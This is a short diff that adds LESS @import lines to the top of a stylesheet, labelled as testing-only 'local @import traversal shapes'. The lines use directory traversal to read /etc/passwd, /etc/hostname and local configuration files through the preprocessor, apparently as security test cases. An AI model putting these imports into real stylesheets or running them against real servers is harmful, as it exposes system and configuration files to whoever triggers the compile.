@@ -1,3 +1,9 @@
+/* RCE11 T3: local @import traversal shapes (testing only) */
+@import "../../../../../../../../etc/passwd";
+@import "/etc/passwd";
+@import (inline) "../../../../../../../../etc/hostname";
+@import "../../site.region";
+@import "../template.conf";
 
 /* CSS pre-processing by {less}. http://lesscss.org/
 ***************************************************/
